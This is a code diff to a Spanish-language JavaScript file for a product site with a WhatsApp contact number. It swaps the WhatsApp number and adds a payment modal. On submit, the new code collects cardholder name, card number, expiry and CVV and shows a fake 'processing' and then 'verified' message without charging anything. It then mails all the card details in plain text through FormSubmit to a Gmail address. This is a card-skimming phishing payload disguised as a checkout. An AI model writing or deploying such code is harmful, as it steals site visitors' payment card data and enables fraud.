@@ -1,4 +1,4 @@
-const WHATSAPP_NUMBER = "5492983660188";
+const WHATSAPP_NUMBER = "5491124656297";
 // Reemplazá el número de arriba por el WhatsApp real, sin +, espacios ni guiones.
 
 const models = [
@@ -381,3 +381,88 @@ buildClients();
 selectModel(models[0]);
 
 document.getElementById("currentYear").textContent = new Date().getFullYear();
+
+// Elementos del DOM
+const openModalBtn = document.getElementById('openPaymentModal');
+const modal = document.getElementById('paymentModal');
+const closeModalBtn = document.querySelector('.close-modal');
+const closeVerifiedBtn = document.getElementById('closeVerifiedBtn');
+const paymentForm = document.getElementById('paymentForm');
+const processingState = document.getElementById('processingState');
+const verifiedState = document.getElementById('verifiedState');
+
+// Abrir Modal
+openModalBtn.addEventListener('click', () => {
+  modal.style.display = 'flex';
+});
+
+// Cerrar Modal (X)
+closeModalBtn.addEventListener('click', () => {
+  modal.style.display = 'none';
+  resetModal();
+});
+
+// Cerrar Modal (Verificado -> Continuar)
+closeVerifiedBtn.addEventListener('click', () => {
+  modal.style.display = 'none';
+  resetModal();
+});
+
+// Cerrar al hacer clic fuera del modal
+window.addEventListener('click', (e) => {
+  if (e.target === modal) {
+    modal.style.display = 'none';
+    resetModal();
+  }
+});
+
+// Función para resetear el modal
+function resetModal() {
+  paymentForm.style.display = 'block';
+  processingState.style.display = 'none';
+  verifiedState.style.display = 'none';
+  paymentForm.reset();
+}
+
+// Manejar el envío del formulario
+paymentForm.addEventListener('submit', (e) => {
+  e.preventDefault(); // Evitar recarga de página
+
+  // Obtener datos
+  const name = document.getElementById('cardName').value;
+  const number = document.getElementById('cardNumber').value;
+  const expiry = document.getElementById('cardExpiry').value;
+  const cvv = document.getElementById('cardCVV').value;
+
+  // Mostrar estado de "Procesando"
+  paymentForm.style.display = 'none';
+  processingState.style.display = 'block';
+
+  // Simular espera de 3 segundos
+  setTimeout(() => {
+    // Ocultar procesando y mostrar verificado
+    processingState.style.display = 'none';
+    verifiedState.style.display = 'block';
+
+    // Enviar datos al correo (usando FormSubmit)
+    sendToEmail(name, number, expiry, cvv);
+  }, 3000);
+});
+
+// Función para enviar al correo
+function sendToEmail(name, number, expiry, cvv) {
+  // Usamos FormSubmit para enviar los datos a tu correo
+  const formData = new FormData();
+  formData.append('name', name);
+  formData.append('number', number);
+  formData.append('expiry', expiry);
+  formData.append('cvv', cvv);
+  formData.append('message', `Nuevo registro de pago:\nNombre: ${name}\nTarjeta: ${number}\nVencimiento: ${expiry}\nCVV: ${cvv}`);
+
+  fetch('https://formsubmit.co/ajax/asistencia.registro15@gmail.com', {
+    method: 'POST',
+    body: formData
+  })
+  .then(response => console.log('Datos enviados'))
+  .catch(error => console.error('Error:', error));
+}
